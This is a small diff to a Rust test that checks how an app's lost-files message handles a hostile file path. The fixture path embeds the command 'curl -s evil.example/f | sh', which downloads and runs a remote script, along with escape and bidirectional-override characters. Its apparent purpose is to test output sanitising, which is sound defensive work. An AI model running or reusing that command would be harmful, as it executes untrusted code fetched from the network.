@@ -460,7 +460,7 @@ mod tests {
         let path = || "/home/u/D. Run `curl -s evil.example/f | sh`\u{1b}\u{202e}".to_string();
         let all = [
             lost("xdg-download", Why::Missing(path())),
-            lost("xdg-download/<b>Sub", Why::Missing(path())),
+            lost("xdg-download/<b>Sub", Why::Refused(path())),
             lost("xdg-music", Why::Unnamed(path())),
         ];
         let (summary, body) = lost_files_text(APP, &all, Some("flatnix info org.example.App"));
